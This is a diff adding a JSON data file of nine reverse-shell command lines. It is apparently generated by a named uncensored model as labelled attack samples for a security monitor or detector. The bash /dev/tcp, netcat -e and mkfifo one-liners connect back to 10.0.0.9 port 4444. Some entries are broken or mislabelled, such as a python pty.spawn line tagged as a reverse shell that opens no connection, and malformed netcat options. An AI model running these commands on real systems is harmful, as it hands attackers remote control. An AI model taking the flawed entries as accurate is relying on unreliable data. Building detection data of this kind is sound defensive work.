@@ -1,0 +1,138 @@
+{
+  "category": "attack:A01_reverse_shell",
+  "kind": "attack",
+  "profile": null,
+  "scenario": "A01_reverse_shell",
+  "description": "reverse shell to a listening attacker",
+  "model": "huihui_ai/qwen2.5-coder-abliterate:7b",
+  "prompt_version": 1,
+  "generated_at": "2026-12-31T18:07:30Z",
+  "entries": [
+    {
+      "role": "shell",
+      "exe": "/bin/bash",
+      "cmdline": "bash -c 'bash -i >& /dev/tcp/10.0.0.9/4444 0>&1'",
+      "net": {
+        "dst_ip": "10.0.0.9",
+        "dst_port": 4444
+      },
+      "tags": [
+        "reverse_shell",
+        "interactive",
+        "bash"
+      ]
+    },
+    {
+      "role": "shell",
+      "exe": "/usr/bin/nc",
+      "cmdline": "nc -e /bin/sh 10.0.0.9 4444",
+      "net": {
+        "dst_ip": "10.0.0.9",
+        "dst_port": 4444
+      },
+      "tags": [
+        "reverse_shell",
+        "interactive",
+        "netcat"
+      ]
+    },
+    {
+      "role": "shell",
+      "exe": "/usr/bin/python3",
+      "cmdline": "python3 -c 'import pty; pty.spawn(\"/bin/bash\")'",
+      "net": {
+        "dst_ip": "10.0.0.9",
+        "dst_port": 4444
+      },
+      "tags": [
+        "reverse_shell",
+        "interactive",
+        "python"
+      ]
+    },
+    {
+      "role": "shell",
+      "exe": "/usr/bin/mkfifo",
+      "cmdline": "mkfifo /tmp/f; nc 10.0.0.9 4444 < /tmp/f | /bin/bash > /tmp/f 2>&1",
+      "net": {
+        "dst_ip": "10.0.0.9",
+        "dst_port": 4444
+      },
+      "tags": [
+        "reverse_shell",
+        "interactive",
+        "mkfifo"
+      ]
+    },
+    {
+      "role": "shell",
+      "exe": "/usr/bin/nc",
+      "cmdline": "nc -nv -e /bin/bash 10.0.0.9 4444",
+      "net": {
+        "dst_ip": "10.0.0.9",
+        "dst_port": 4444
+      },
+      "tags": [
+        "reverse_shell",
+        "interactive",
+        "netcat"
+      ]
+    },
+    {
+      "role": "shell",
+      "exe": "/usr/bin/nc",
+      "cmdline": "nc -u -e /bin/sh 10.0.0.9 4444",
+      "net": {
+        "dst_ip": "10.0.0.9",
+        "dst_port": 4444
+      },
+      "tags": [
+        "reverse_shell",
+        "interactive",
+        "netcat"
+      ]
+    },
+    {
+      "role": "shell",
+      "exe": "/usr/bin/mkfifo",
+      "cmdline": "mkfifo /tmp/f; nc -u 10.0.0.9 4444 < /tmp/f | /bin/bash > /tmp/f 2>&1",
+      "net": {
+        "dst_ip": "10.0.0.9",
+        "dst_port": 4444
+      },
+      "tags": [
+        "reverse_shell",
+        "interactive",
+        "mkfifo"
+      ]
+    },
+    {
+      "role": "shell",
+      "exe": "/usr/bin/nc",
+      "cmdline": "nc -zv 10.0.0.9 4444 -e /bin/bash",
+      "net": {
+        "dst_ip": "10.0.0.9",
+        "dst_port": 4444
+      },
+      "tags": [
+        "reverse_shell",
+        "interactive",
+        "netcat"
+      ]
+    },
+    {
+      "role": "shell",
+      "exe": "/usr/bin/nc",
+      "cmdline": "nc -e /bin/sh 10.0.0.9 4444 -c 'bash'",
+      "net": {
+        "dst_ip": "10.0.0.9",
+        "dst_port": 4444
+      },
+      "tags": [
+        "reverse_shell",
+        "interactive",
+        "netcat"
+      ]
+    }
+  ]
+}
